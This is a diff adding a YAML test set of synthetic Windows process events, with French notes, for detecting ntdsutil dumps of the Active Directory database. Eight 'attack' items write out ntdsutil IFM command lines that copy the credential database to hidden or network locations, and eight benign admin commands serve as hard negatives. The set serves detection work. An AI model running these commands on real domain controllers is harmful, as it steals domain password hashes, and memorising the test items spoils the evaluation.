@@ -1,0 +1,192 @@
+- id: t1003_003_ntds-test2-a1
+  split: test2
+  kind: attack
+  source: synthetic
+  note: 'IFM complet avec noms longs des commandes, sortie dans Temp.'
+  event:
+    Image: C:\Windows\System32\ntdsutil.exe
+    OriginalFileName: ntdsutil.exe
+    CommandLine: 'ntdsutil.exe "activate instance ntds" ifm "create full C:\Windows\Temp\n" quit quit'
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\adm_ben
+    IntegrityLevel: High
+- id: t1003_003_ntds-test2-a2
+  split: test2
+  kind: attack
+  source: synthetic
+  note: 'IFM avec le dossier SYSVOL, sortie dans PerfLogs.'
+  event:
+    Image: C:\Windows\System32\ntdsutil.exe
+    OriginalFileName: ntdsutil.exe
+    CommandLine: 'ntdsutil "ac i ntds" "ifm" "create sysvol full c:\perflogs\ifm" q q'
+    ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    User: CORP\adm_lopez
+    IntegrityLevel: High
+- id: t1003_003_ntds-test2-a3
+  split: test2
+  kind: attack
+  source: synthetic
+  note: 'IFM écrit directement sur un partage réseau.'
+  event:
+    Image: C:\Windows\System32\ntdsutil.exe
+    OriginalFileName: ntdsutil.exe
+    CommandLine: 'ntdsutil.exe "ac i ntds" ifm "create full \\10.1.2.3\dump$\ifm" q q'
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\adm_dupont
+    IntegrityLevel: High
+- id: t1003_003_ntds-test2-a4
+  split: test2
+  kind: attack
+  source: synthetic
+  note: 'Tout en majuscules, chaque argument entre guillemets.'
+  event:
+    Image: C:\Windows\System32\ntdsutil.exe
+    OriginalFileName: ntdsutil.exe
+    CommandLine: 'NTDSUTIL.EXE "AC I NTDS" "IFM" "CREATE FULL C:\USERS\PUBLIC\X" "Q" "Q"'
+    ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    User: CORP\adm_ben
+    IntegrityLevel: High
+- id: t1003_003_ntds-test2-a5
+  split: test2
+  kind: attack
+  source: synthetic
+  note: 'Lancé par WMI en SYSTEM, chemin complet de l''outil.'
+  event:
+    Image: C:\Windows\System32\ntdsutil.exe
+    OriginalFileName: ntdsutil.exe
+    CommandLine: 'C:\Windows\System32\ntdsutil.exe "activate instance ntds" "ifm" "create full C:\ProgramData\ifm_dc01" "q" "q"'
+    ParentImage: C:\Windows\System32\wbem\WmiPrvSE.exe
+    User: NT AUTHORITY\SYSTEM
+    IntegrityLevel: System
+- id: t1003_003_ntds-test2-a6
+  split: test2
+  kind: attack
+  source: synthetic
+  note: 'Variante IFM pour contrôleur en lecture seule (create rodc).'
+  event:
+    Image: C:\Windows\System32\ntdsutil.exe
+    OriginalFileName: ntdsutil.exe
+    CommandLine: 'ntdsutil "ac i ntds" "ifm" "create rodc C:\Temp\r" q q'
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\adm_lopez
+    IntegrityLevel: High
+- id: t1003_003_ntds-test2-a7
+  split: test2
+  kind: attack
+  source: synthetic
+  note: 'Lancé à distance par WinRM, chemin de l''outil entre guillemets.'
+  event:
+    Image: C:\Windows\System32\ntdsutil.exe
+    OriginalFileName: ntdsutil.exe
+    CommandLine: '"C:\Windows\system32\ntdsutil.exe" "ac i ntds" "ifm" "create full C:\Users\svc_bkp\AppData\Local\Temp\i" q q'
+    ParentImage: C:\Windows\System32\wsmprovhost.exe
+    User: CORP\svc_bkp
+    IntegrityLevel: High
+- id: t1003_003_ntds-test2-a8
+  split: test2
+  kind: attack
+  source: synthetic
+  note: 'Lancé par une tâche planifiée, sortie dans un dossier système peu surveillé.'
+  event:
+    Image: C:\Windows\System32\ntdsutil.exe
+    OriginalFileName: ntdsutil.exe
+    CommandLine: 'ntdsutil "ac i ntds" "ifm" "create full C:\Windows\debug\ifm" "q" "q"'
+    ParentImage: C:\Windows\System32\svchost.exe
+    User: NT AUTHORITY\SYSTEM
+    IntegrityLevel: System
+- id: t1003_003_ntds-test2-n1
+  split: test2
+  kind: hard_negative
+  source: synthetic
+  note: 'Nettoyage des métadonnées après le retrait d''un ancien contrôleur.'
+  event:
+    Image: C:\Windows\System32\ntdsutil.exe
+    OriginalFileName: ntdsutil.exe
+    CommandLine: 'ntdsutil "metadata cleanup" "connections" "connect to server DC01" q "select operation target" "list domains" q q'
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\adm_lopez
+    IntegrityLevel: High
+- id: t1003_003_ntds-test2-n2
+  split: test2
+  kind: hard_negative
+  source: synthetic
+  note: 'Affichage de la taille et de l''emplacement des fichiers de la base.'
+  event:
+    Image: C:\Windows\System32\ntdsutil.exe
+    OriginalFileName: ntdsutil.exe
+    CommandLine: 'ntdsutil "ac i ntds" "files" "info" q q'
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\adm_ben
+    IntegrityLevel: High
+- id: t1003_003_ntds-test2-n3
+  split: test2
+  kind: hard_negative
+  source: synthetic
+  note: 'Analyse de cohérence de la base sans copie.'
+  event:
+    Image: C:\Windows\System32\ntdsutil.exe
+    OriginalFileName: ntdsutil.exe
+    CommandLine: 'ntdsutil "ac i ntds" "semantic database analysis" "go" q q'
+    ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    User: CORP\adm_dupont
+    IntegrityLevel: High
+- id: t1003_003_ntds-test2-n4
+  split: test2
+  kind: hard_negative
+  source: synthetic
+  note: 'Vérification de l''intégrité de la base avant une maintenance.'
+  event:
+    Image: C:\Windows\System32\ntdsutil.exe
+    OriginalFileName: ntdsutil.exe
+    CommandLine: 'ntdsutil "ac i ntds" "files" "integrity" q q'
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\adm_lopez
+    IntegrityLevel: High
+- id: t1003_003_ntds-test2-n5
+  split: test2
+  kind: hard_negative
+  source: synthetic
+  note: 'Média IFM préparé par le compte de sauvegarde pour installer un nouveau contrôleur.'
+  event:
+    Image: C:\Windows\System32\ntdsutil.exe
+    OriginalFileName: ntdsutil.exe
+    CommandLine: 'ntdsutil "ac i ntds" "ifm" "create full D:\Sauvegardes\IFM_DC01" q q'
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\svc_backup
+    IntegrityLevel: High
+- id: t1003_003_ntds-test2-n6
+  split: test2
+  kind: hard_negative
+  source: synthetic
+  note: 'Transfert du rôle PDC vers un autre contrôleur lors d''une maintenance.'
+  event:
+    Image: C:\Windows\System32\ntdsutil.exe
+    OriginalFileName: ntdsutil.exe
+    CommandLine: 'ntdsutil "roles" "connections" "connect to server DC02.corp.local" q "transfer PDC" q q'
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\adm_ben
+    IntegrityLevel: High
+- id: t1003_003_ntds-test2-n7
+  split: test2
+  kind: hard_negative
+  source: synthetic
+  note: 'Liste des partitions du domaine.'
+  event:
+    Image: C:\Windows\System32\ntdsutil.exe
+    OriginalFileName: ntdsutil.exe
+    CommandLine: 'ntdsutil "partition management" "connections" "connect to server DC01" q "list" q q'
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\adm_dupont
+    IntegrityLevel: High
+- id: t1003_003_ntds-test2-n8
+  split: test2
+  kind: hard_negative
+  source: synthetic
+  note: 'Liste des instantanés existants de la base.'
+  event:
+    Image: C:\Windows\System32\ntdsutil.exe
+    OriginalFileName: ntdsutil.exe
+    CommandLine: 'ntdsutil "snapshot" "activate instance ntds" "list all" q q'
+    ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    User: CORP\adm_lopez
+    IntegrityLevel: High
